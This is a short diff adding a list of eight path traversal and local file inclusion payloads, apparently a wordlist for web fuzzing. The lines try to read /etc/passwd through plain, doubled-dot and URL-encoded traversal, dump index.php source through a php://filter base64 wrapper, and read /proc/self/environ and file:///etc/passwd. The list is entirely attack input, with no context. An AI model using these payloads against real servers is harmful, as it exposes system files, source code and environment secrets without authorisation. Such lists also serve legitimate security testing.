@@ -1,0 +1,8 @@
+../../../../etc/passwd
+../../../../../../etc/passwd
+....//....//....//etc/passwd
+%2e%2e/%2e%2e/%2e%2e/etc/passwd
+/etc/passwd
+php://filter/convert.base64-encode/resource=index.php
+../../../../proc/self/environ
+file:///etc/passwd
